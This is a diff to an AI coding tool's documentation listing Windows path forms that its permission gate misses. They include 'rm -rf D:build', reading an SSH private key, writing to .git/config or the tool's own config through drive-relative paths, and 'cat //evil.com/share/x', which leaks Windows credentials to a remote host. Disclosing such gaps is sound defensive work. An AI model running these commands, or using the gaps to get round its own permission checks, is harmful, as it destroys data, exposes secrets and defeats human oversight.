@@ -213,6 +213,10 @@ a place the gate protects and is judged safe:
 - a path relative to another drive's current folder: `rm -rf D:build`
 - a second home folder on another drive (a network `HOMEDRIVE` such as `H:`):
   `cat /h/.ssh/id_rsa` is not a read of a key
+- a path from the current folder of a drive, which is the workspace when it is
+  on that drive: `echo x > C:.git/config`, `echo x > C:.lulu/config.yaml`
+- a network share: `cat //evil.com/share/x` connects to the server with your
+  Windows credentials
 
 `auto` and `bypass` run these; `manual` asks, since none only reads inside the
 workspace.
